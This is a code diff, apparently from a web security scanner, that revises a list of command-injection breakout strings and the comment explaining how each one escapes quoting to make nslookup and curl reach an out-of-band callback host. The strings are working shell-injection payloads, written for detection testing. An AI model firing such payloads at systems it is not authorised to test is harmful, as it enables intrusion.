@@ -58,18 +58,20 @@ module Gori
         # else `http://#{payload}`). Concatenated AFTER the parameter's original value so a
         # legitimate leading command (`ping <value>`) still parses and the shell then reaches
         # ours. The value has to PARSE wherever it lands, since a shell runs nothing of a line it
-        # cannot read: the first fragment is for a value outside quotes (`|`, `&`, a newline, and a
-        # `#` that hides the rest), the second closes a double quote and the third a single one. Each
-        # hides what follows it. Every one triggers the SAME callback, attributed by token, which is
+        # cannot read. So every fragment holds an even number of either quote: the first is for a value
+        # outside quotes, the second closes a double quote and opens it again, the third does so with a
+        # single one, and the newline stands outside all of them. No `#` hides the rest, since that
+        # would take the `)` of a surrounding `$(…)` along. Every one triggers the SAME callback, attributed by token, which is
         # what makes this a single-request check. `nslookup` covers DNS-capable providers
         # (Linux/macOS/Windows); `curl "URL"` is what uniquely confirms webhook.site/postbin/
         # custom-http, whose nonce lives in the path or query. Double-quoted so a custom-http
         # `?oid=`/`&oid=` does not background in the shell. Windows' `cmd` runs the first fragment's
-        # chain. The backticks run inside a double-quoted value that filters `"`.
+        # chain. The backticks and `$()` run inside double quotes too, and need none of `;`, `|` and `&`.
         BREAKOUTS = [
-          "|nslookup HOST&nslookup HOST&curl \"URL\"&\nnslookup HOST\n: `nslookup HOST` #",
-          "\";nslookup HOST;curl \"URL\";#",
-          "';nslookup HOST;curl \"URL\";#",
+          "|nslookup HOST&nslookup HOST&curl \"URL\"&: `nslookup HOST`$(nslookup HOST) ",
+          "\";nslookup HOST;curl \"URL\";: \" ",
+          "';nslookup HOST;curl \"URL\";: '",
+          "\nnslookup HOST\n: ",
         ]
 
         def info : RuleInfo
